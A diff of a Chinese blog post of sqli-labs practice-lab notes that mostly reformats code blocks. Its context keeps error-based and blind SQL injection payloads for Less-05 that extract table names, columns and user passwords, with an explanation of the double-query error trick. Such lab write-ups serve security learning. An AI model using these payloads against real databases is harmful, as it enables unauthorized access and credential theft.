@@ -6,11 +6,12 @@ tags: ["Web", "Sec", "VulLab"]
 aliases: ["/2023/VulLabs/sqlilabs/"]
 ---
 
+https://blog.csdn.net/wang_624/article/details/101913584
+
 ## Basic Challenges
 
 ### Less-01
-
-```text
+```
 - 正常访问
 http://192.144.236.48:51494/Less-1/?id=1
 
@@ -46,8 +47,7 @@ http://192.144.236.48:51494/Less-1/?id=1
 ### Less-05
 
 看似盲注，可用双注来显示想要的内容
-
-```text
+```
 as ： 别名
 rand: 遵循四舍五入把原值转化为指定小数位数
 floor: 向下舍入为指定小数位数
@@ -60,19 +60,15 @@ select count(*),concat_ws(char(32,58,32),([查询语句]),floor(rand(0)*2)) as a
 - 原理
 简单来说就是count等聚合函数之后，如果使用分组语句，就会把查询的一部分以错误的形式显示出来，即人为的制造一个错误来显示需要的内容
 ```
-
 注入方式：
-
-```text
+```
 -1' union select 1,count(*),concat(0x3a,([select database()]),0x3a,floor(rand()*2))a from information_schema.columns group by a--+
 -1' union select count(*),2,concat( '~',(select table_name from information_schema.tables where table_schema = 'security' limit 3,1),'~',floor(rand()*2)) as a from information_schema.schemata group by a %23 //获取表 users
 -1' union select count(*),1,concat( '~',(select column_name from information_schema.columns where table_name= 'users' limit 2,1),'~',floor(rand()*2)) as a from information_schema.schemata group by a %23  // 这里爆出了他三个字段，注意如果字段不存在也是返回you are in
 -1' union select count(*),1,concat( '~',(select concat(id,username,password) from users limit 2,1),'~',floor(rand()*2)) as a from information_schema.schemata group by a %23  // 成功拿到 password username
 ```
-
 此外还可用盲注：
-
-```text
+```
 介绍几个语法：
 截取字符串：
     left: Left ( string, n )  得到字符串左部指定个数的字符，
@@ -104,125 +100,64 @@ ifnull(exp1,exp2) exp1 不为null 则IFNULL()的返回值为exp1; 否则其返�
 同 05 但为双引号闭合
 
 ### Less-07
-
 ### Less-08
-
 ### Less-09
-
 ### Less-10
-
 ### Less-11
-
 ### Less-12
-
 ### Less-13
-
 ### Less-14
-
 ### Less-15
-
 ### Less-16
-
 ### Less-17
-
 ### Less-18
-
 ### Less-19
-
 ### Less-20
-
 ### Less-21
-
 ### Less-22
-
 ### Less-23
-
 ### Less-24
-
 ### Less-25
-
 ### Less-26
-
 ### Less-27
-
 ### Less-28
-
 ### Less-29
-
 ### Less-30
-
 ### Less-31
-
 ### Less-32
-
 ### Less-33
-
 ### Less-34
-
 ### Less-35
-
 ### Less-36
-
 ### Less-37
-
 ### Less-38
-
 ### Less-39
-
 ### Less-40
-
 ### Less-41
-
 ### Less-42
-
 ### Less-43
-
 ### Less-44
-
 ### Less-45
-
 ### Less-46
-
 ### Less-47
-
 ### Less-48
-
 ### Less-49
-
 ### Less-50
-
 ### Less-51
-
 ### Less-52
-
 ### Less-53
-
 ### Less-54
-
 ### Less-55
-
 ### Less-56
-
 ### Less-57
-
 ### Less-58
-
 ### Less-59
-
 ### Less-60
-
 ### Less-61
-
 ### Less-62
-
 ### Less-63
-
 ### Less-64
-
 ### Less-65
-
 ### Less-66
-
 ### Less-67
-
 ### Less-68
